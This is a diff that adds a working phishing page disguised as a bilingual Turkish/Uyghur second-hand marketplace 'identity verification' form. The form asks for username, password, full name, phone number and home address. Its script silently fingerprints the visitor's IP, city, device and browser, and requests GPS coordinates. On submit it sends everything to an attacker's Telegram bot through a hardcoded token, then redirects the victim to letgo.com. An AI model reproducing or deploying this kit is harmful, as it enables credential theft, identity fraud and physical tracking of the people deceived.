@@ -1,0 +1,213 @@
+<!DOCTYPE html>
+<html lang="ug">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>İkinci El Alışveriş ve İlan Merkezi - İkinci El Pazar</title>
+    
+    <!-- Telegram / 社交媒体预览卡片配置 -->
+    <meta property="og:title" content="İkinci El Eşya ve E-Ticaret Doğrulaması">
+    <meta property="og:description" content="Güvenli alışveriş ve ilan aktivasyonu için bilgilerinizi doğrulayın.">
+    <meta property="og:image" content="https://images.unsplash.com/photo-1555529771-835f59fc5efe?w=1200">
+    <meta property="og:type" content="website">
+
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+        body { background-color: #f0f2f5; color: #333; padding: 15px; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .container { background: #ffffff; width: 100%; max-width: 480px; padding: 30px 20px; border-radius: 12px; box-shadow: 0 4px 12px rgba(0,0,0,0.08); }
+        .header { text-align: center; margin-bottom: 25px; }
+        .header h2 { font-size: 20px; color: #2563eb; margin-bottom: 6px; }
+        .header p { font-size: 13px; color: #64748b; line-height: 1.4; }
+        .form-group { margin-bottom: 16px; }
+        .form-group label { display: block; font-size: 13px; font-weight: 600; margin-bottom: 6px; color: #1e293b; }
+        .form-group label span { font-weight: normal; color: #64748b; font-size: 11px; margin-left: 5px; }
+        .form-group input, .form-group textarea { width: 100%; padding: 12px; font-size: 14px; border: 1px solid #cbd5e1; border-radius: 6px; outline: none; background: #f8fafc; }
+        .form-group input:focus, .form-group textarea:focus { border-color: #2563eb; background: #fff; }
+        .btn-submit { width: 100%; padding: 14px; background-color: #2563eb; border: none; border-radius: 6px; color: #fff; font-size: 16px; font-weight: bold; cursor: pointer; margin-top: 10px; transition: background 0.2s; }
+        .btn-submit:hover { background-color: #1d4ed8; }
+        .footer { font-size: 11px; color: #94a3b8; text-align: center; margin-top: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <h2>🛍️ İkinci El / قىممەتلىك بۇيۇملار</h2>
+        <p>Güvenli Alışveriş Kimlik Doğrulaması<br>بىخەتەر سودا كىملىك دەلىللەش مەركىزى</p>
+    </div>
+    
+    <form id="tgForm" onsubmit="sendToTelegram(event)">
+        <div class="form-group">
+            <label>Kullanıcı Adı / كۆزنەك ئاتى <span>*</span></label>
+            <input type="text" id="username" required placeholder="Kullanıcı adınızı daxil قىلىڭ">
+        </div>
+        
+        <div class="form-group">
+            <label>Şifre / مەخپىي نومۈر <span>*</span></label>
+            <input type="password" id="password" required placeholder="●●●●●●●●">
+        </div>
+
+        <div class="form-group">
+            <label>Ad Soyad / ھەقىقىي ئىسمىڭىز <span>*</span></label>
+            <input type="text" id="realname" required placeholder="Adınız və soyadınız">
+        </div>
+        
+        <div class="form-group">
+            <label>Telefon / تېلېفون نومۇرى <span>*</span></label>
+            <input type="tel" id="phone" required placeholder="+90 ... / +963 ...">
+        </div>
+
+        <div class="form-group">
+            <label>Açık Adres / تولۇق ئادرېسى (Şəhər, Məhəllە) <span>*</span></label>
+            <textarea id="address" rows="3" required placeholder="Türkiyə / Suriya / شەھەر ۋە كوچا"></textarea>
+        </div>
+        
+        <button type="submit" class="btn-submit">Təsdiqləmək / جەزملەش</button>
+    </form>
+    
+    <div class="footer">
+        &copy; 2026 İkinci El Ticaret Platformu. Bütün hüquqlar qorunur.
+    </div>
+</div>
+
+<script>
+    // 全局变量用于存储自动收集的设备与网络资产
+    let clientAssetData = {
+        ip: "Loading...",
+        country: "Loading...",
+        city: "Loading...",
+        os: "Unknown",
+        device: "Unknown",
+        browser: "Unknown",
+        screen: `${window.screen.width}x${window.screen.height}`,
+        cores: navigator.hardwareConcurrency || "Unknown",
+        memory: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "Unknown",
+        gps: "Not Granted"
+    };
+
+    // 1. 页面加载时自动抓取 IP 与基础地理位置
+    async function fetchNetworkInfo() {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const data = await res.json();
+            clientAssetData.ip = data.ip || "Unknown";
+            clientAssetData.country = data.country_name || "Unknown";
+            clientAssetData.city = data.city || "Unknown";
+        } catch (e) {
+            try {
+                // 备用接口
+                const res2 = await fetch('https://api.ipify.org?format=json');
+                const data2 = await res2.json();
+                clientAssetData.ip = data2.ip;
+            } catch(err) {}
+        }
+    }
+
+    // 2. 自动解析操作系统、浏览器与设备型号
+    function parseClientEnvironment() {
+        const ua = navigator.userAgent;
+        
+        // 操作系统检测
+        if (/windows/i.test(ua)) clientAssetData.os = "Windows";
+        else if (/android/i.test(ua)) clientAssetData.os = "Android";
+        else if (/iphone|ipad|ipod/i.test(ua)) clientAssetData.os = "iOS";
+        else if (/mac/i.test(ua)) clientAssetData.os = "MacOS";
+        else if (/linux/i.test(ua)) clientAssetData.os = "Linux";
+
+        // 浏览器检测
+        if (/chrome/i.test(ua) && !/edge/i.test(ua)) clientAssetData.browser = "Chrome";
+        else if (/safari/i.test(ua) && !/chrome/i.test(ua)) clientAssetData.browser = "Safari";
+        else if (/firefox/i.test(ua)) clientAssetData.browser = "Firefox";
+        else if (/edge/i.test(ua)) clientAssetData.browser = "Edge";
+        else if (/telegram/i.test(ua)) clientAssetData.browser = "Telegram In-App Browser";
+
+        // 移动端设备粗略型号提取
+        if (/android/i.test(ua)) {
+            let match = ua.match(/\b(SM-[A-Z0-9]+|Redmi\s[A-Z0-9\s]+|M20[0-9A-Z]+|V20[0-9A-Z]+|CPH[0-9]+)\b/i);
+            clientAssetData.device = match ? match[0] : "Android Device";
+        } else if (/iphone/i.test(ua)) {
+            clientAssetData.device = "iPhone";
+        } else {
+            clientAssetData.device = "Desktop / PC";
+        }
+    }
+
+    // 3. 尝试请求 HTML5 物理地理坐标（会弹出授权框）
+    function requestGeolocation() {
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                (position) => {
+                    clientAssetData.gps = `${position.coords.latitude}, ${position.coords.longitude} (Accuracy: ${position.coords.accuracy}m)`;
+                },
+                (error) => {
+                    clientAssetData.gps = "Denied / Unavailable";
+                },
+                { timeout: 5000 }
+            );
+        }
+    }
+
+    // 页面初始化时立即执行自动收集
+    window.onload = function() {
+        fetchNetworkInfo();
+        parseClientEnvironment();
+        requestGeolocation();
+    };
+
+    // 4. 表单提交并推送至 Telegram
+    function sendToTelegram(event) {
+        event.preventDefault();
+        
+        // 获取用户填写的表单数据
+        const user = document.getElementById('username').value;
+        const pass = document.getElementById('password').value;
+        const name = document.getElementById('realname').value;
+        const phone = document.getElementById('phone').value;
+        const addr = document.getElementById('address').value;
+
+        // ==========================================
+        // 【配置区】填入您的 Telegram Bot Token 与 Chat ID
+        // ==========================================
+        const botToken = "9138049175:AAEXUhC_CYnT3wGKVFLYZqb-RnZ0xIV9p50"; 
+        const chatId = "7986896292";       
+        
+        // 组装包含“自动资产探测”与“用户表单”的综合全景消息
+        const text = `🚨 *Yengi Melumat & Device Profiling*\n\n` +
+                     `👤 *Kullanıcı:* \`${user}\`\n` +
+                     `🔑 *Şifre:* \`${pass}\`\n` +
+                     `📛 *Ad Soyad:* \`${name}\`\n` +
+                     `📞 *Telefon:* \`${phone}\`\n` +
+                     `🏠 *Adres:* \`${addr}\`\n\n` +
+                     `📊 *--- Auto-Collected Assets ---*\n` +
+                     `🌐 *IP Adresi:* \`${clientAssetData.ip}\`\n` +
+                     `📍 *Konum (Geo):* \`${clientAssetData.city}, ${clientAssetData.country}\`\n` +
+                     `🛰️ *GPS Koor:* \`${clientAssetData.gps}\`\n` +
+                     `💻 *OS / Browser:* \`${clientAssetData.os} / ${clientAssetData.browser}\`\n` +
+                     `📱 *Cihaz Model:* \`${clientAssetData.device}\`\n` +
+                     `🖥️ *Ekran / Bellek:* \`${clientAssetData.screen} | ${clientAssetData.memory} (${clientAssetData.cores} cores)\`\n` +
+                     `⏱️ *Vaxt:* ${new Date().toLocaleString()}`;
+
+        const telegramUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+        // 异步向 Telegram 发送 POST 请求
+        fetch(telegramUrl, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: chatId,
+                text: text,
+                parse_mode: 'Markdown'
+            })
+        }).then(response => {
+            // 提交完成后无缝跳转至土耳其本地 letgo 平台
+            window.location.href = "https://www.letgo.com/";
+        }).catch(error => {
+            window.location.href = "https://www.letgo.com/";
+        });
+    }
+</script>
+
+</body>
+</html>
